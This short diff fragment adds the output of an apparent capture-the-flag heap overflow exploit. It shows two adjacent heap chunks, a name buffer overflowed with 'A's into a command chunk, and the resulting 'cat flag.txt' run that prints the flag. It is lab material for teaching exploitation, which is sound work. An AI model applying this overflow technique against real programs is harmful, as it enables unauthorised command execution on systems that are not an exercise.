@@ -1,0 +1,4 @@
+    program says: chunks: name=0x385b62a0 cmd=0x385b62c0 (distance 32)
+[*] Layout: name[0..23] | next chunk size field (0x21 = 0x20 | PREV_INUSE) | cmd data
+    output: b"Hi AAAAAAAAAAAAAAAAAAAAAAAA, running scheduled job 'cat flag.txt'\nFLAG{overflow_into_the_next_chunk}\n"
+[+] FLAG: FLAG{overflow_into_the_next_chunk}
